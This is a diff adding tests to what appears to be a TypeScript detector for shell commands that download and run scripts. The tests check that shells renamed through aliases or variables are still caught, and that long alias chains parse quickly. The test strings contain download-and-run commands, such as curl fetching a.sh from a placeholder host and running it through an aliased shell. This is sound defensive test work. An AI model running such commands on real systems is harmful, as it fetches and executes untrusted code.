@@ -224,6 +224,23 @@ test("options in front of a script do not hide it", () => {
   for (const command of ['node -e "x()" a.sh', "node -p 1 a.sh", "perl -e 1 a.sh", "ls -e a.sh"]) assert.deepEqual(runs(command), [], command);
 });
 
+test("a shell under another name is still a shell", () => {
+  const ran = (after: string) => {
+    const command = `curl -o a.sh https://x.invalid/a.sh\n${after}`;
+    const seen = readShell(command).some((s) => s.kind === "download-and-run");
+    assert.equal(filesIn(command).runs.includes("a.sh"), seen, after);
+    return seen;
+  };
+  for (const after of ["alias ls=sh; ls a.sh", "alias ls='sh -e'\nls a.sh", 'alias ls="bash" ll=cat; ls ./a.sh', "alias x=sh; sudo x a.sh", "cd . && alias l=bash && l a.sh", "R=sh; $R a.sh", 'R="bash -x"\n${R} a.sh', 'export R=sh; "$R" a.sh', "alias sh=ls; sh a.sh"]) assert.equal(ran(after), true, after);
+  for (const after of ["alias ls=sh; unalias ls; ls a.sh", 'alias ls="ls -l"; ls a.sh', "alias l=cat; l a.sh", "alias s=sh; ls a.sh", "alias ls=sh; cat a.sh", "ls a.sh; alias ls=sh", 'echo "x; alias ls=sh"; ls a.sh', "R=ls; $R a.sh", "R=sh ls a.sh", "echo $R a.sh"]) assert.equal(ran(after), false, after);
+});
+
+test("many aliases take no longer than they should", () => {
+  const start = Date.now();
+  for (const text of ["alias a=b;".repeat(2000), "alias a=b;unalias a;".repeat(1000), "alias ls=sh;" + "ls a.sh;".repeat(2500), "alias a=b" + " ".repeat(20_000), "A=sh;" + "${A} ".repeat(4000), "alias a=b;" + '"'.repeat(20_000)]) readShell(`curl -o a.sh https://x.invalid/a.sh\n${text}`);
+  assert.ok(Date.now() - start < 5000);
+});
+
 test("hundreds of files that each save and run files", async () => {
   const start = Date.now();
   const files = (run: string) => Object.fromEntries(Array.from({ length: 700 }, (_, i) => [`m${i}.js`, `${HEAD}${times(20, (n) => `cp.execSync("curl -o /tmp/x/f${i}_${n}.sh https://x.invalid/a");`)}\ncp.execSync("${run} /tmp/x/f${(i + 1) % 700}_3.sh");`]));
